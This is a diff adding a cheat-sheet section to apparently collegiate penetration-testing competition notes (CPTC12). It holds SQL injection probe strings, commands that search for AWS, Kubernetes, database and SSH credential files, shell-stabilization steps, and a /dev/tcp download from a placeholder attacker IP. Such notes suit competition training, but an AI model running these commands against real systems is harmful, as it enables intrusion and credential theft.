@@ -2,7 +2,7 @@
 
 ---
 
-Season: CPTC12 (2026–2027) | Client/Theme: Butters Family Farm (theme park) | Last updated: 2026-10-21
+Season: CPTC12 (2026–2027) | Client/Theme: Butters Family Farm (theme park) | Last updated: 2026-12-27
 
 ---
 
@@ -23,6 +23,66 @@ Season: CPTC12 (2026–2027) | Client/Theme: Butters Family Farm (theme park) | 
 ```bash
 sudo apt install kali-linux-large
 ```
+## added stuff
+
+check for SQLinject
+```bash
+'
+"
+\
+')
+id=43-1
+id=42
+' AND '1'='1
+' AND '1'='2
+' AND SLEEP(5)-- - (MySQL)
+'; SELECT pg_sleep(5)-- (Postgres)
+'; WAITFOR DELAY '0:0:5'-- (MSSQL)
+```
+most test different types.
+
+```bash
+sudo -V | head -1
+``` bash
+echo $PATH
+```bash
+env
+```bash
+ls -la ~/.aws ~/.kube ~/.docker ~/.pgpass ~/.my.cnf 2>/dev/null
+```bash
+find / -name "*.sock" 2>/dev/null
+```bash
+env | grep -i docker
+```bash
+lsblk; ls /dev | wc -l
+```bash
+mount | grep cgroup
+```
+Shell stabilizatrion of needed:
+```bash
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+
+Ctrl + z
+
+stty raw -echo; fg
+
+export TERM=xterm
+```
+taking files out without curl:
+```bash
+nc -lvnp 9001 < tool on our machine
+
+cat < /dev/tcp/YOUR_IP/9001 > /tmp/tool
+
+last resort:
+base64 -w0 file
+```
+```bash
+find / -writable -type d -not -path "/proc/*" -not -path "/sys/*" -not -path "/dev/*" 2>/dev/null
+
+find / -type f \( -name "*.env" -o -name "*.bak" -o -name "*.kdbx" -o -name "id_rsa*" -o -name "*.sqlite*" \) 2>/dev/null
+```
+
 
 ## 1. First in a system
 
